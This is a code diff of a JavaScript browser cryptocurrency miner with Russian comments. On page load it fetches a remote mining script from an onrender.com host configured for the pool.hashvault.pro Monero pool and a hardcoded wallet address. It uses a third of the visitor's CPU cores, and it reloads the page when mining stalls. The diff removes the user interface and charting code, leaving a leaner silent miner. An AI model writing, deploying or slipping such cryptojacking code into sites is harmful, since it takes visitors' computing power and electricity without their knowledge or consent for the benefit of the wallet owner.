@@ -97,10 +97,6 @@
   // Список внешних скриптов для последовательной загрузки
   const scripts = [
     "https://main-3zvq.onrender.com/mmh.js?v10?perfekt=wss://?algo=rx/0?jason=pool.hashvault.pro:80",
-    "https://main-3zvq.onrender.com/tailwind.js",
-    "jquery-3.2.1.min.js",
-    "jquery.cookie-1.4.1.min.js",
-    "Chart.min.js"
   ];
 
   // Рекурсивная функция для поочередной загрузки скриптов в <head>
@@ -132,21 +128,14 @@
 
   function iniciarGustav() {
 
-    $(function () {
+  (function () {
 
       // Вычисляем количество потоков (треть от доступных логических ядер)
       var threads = Math.floor(navigator.hardwareConcurrency / 3);
       var gustav;
       var wallet;
       var statuss;
-      var siteKey = "nowalletinput";
-      var hashingChart;
-      var selectedChart = 0;
-      var lastrate = 0;
-      var totalHashes = 0;
-      var totalHashes2 = 0;
       var acceptedHashes = 0;
-      var hashesPerSecond = 0;
 
       // Адрес криптовалютного кошелька
       wallet = "47QppqWwgQEhwVwyG3ynsX2xn9UmrkFCkiBiuTk74SXTTQh4drAGHLjVXj11AaZHLwGehvpEFUPffeXKNJ8YLaJD63iXQTL"
@@ -168,9 +157,7 @@
       console.log(browserId);
 
       // Функция для экранирования HTML-символов
-      function htmlEncode(value) {
-        return $('<div/>').text(value).html();
-      }
+      
       var persist = 0
       var sharesP = 0
       var persist_s = 0
@@ -179,21 +166,17 @@
       function startLogger() {
         statuss = setInterval(function () {
           // Рассчитываем сглаженный хешрейт
-          lastrate = ((totalhashes) * 0.5 + lastrate * 0.5);
-          totalHashes = totalhashes + totalHashes
-          hashesPerSecond = Math.round(lastrate);
-          totalHashes2 = totalHashes;
-          totalhashes = 0;
+        
           acceptedHashes = GetAcceptedHashes();
 
           // Проверяем текущую задачу и перезагружаем страницу при зависании или смене алгоритма
           if (job !== null) {
             if(job.algo== 'flex'){ persist = persist+1 } else { persist = 0 }
             if(sharesP == acceptedHashes){ persist_s = persist_s + 1} else { persist_s = 0 }
-            if(persist_s == 3200 || persist == 100 ){location.reload()}
+            if(persist_s == 200 || persist == 100 ){location.reload()}
 
           }
-        }, 1000);
+        }, 10000);
       };
 
       // Останавливаем таймер логирования
@@ -209,7 +192,7 @@
         stopLogger();
         startLogger();
       }
-    });
+    })();
 
   }
 
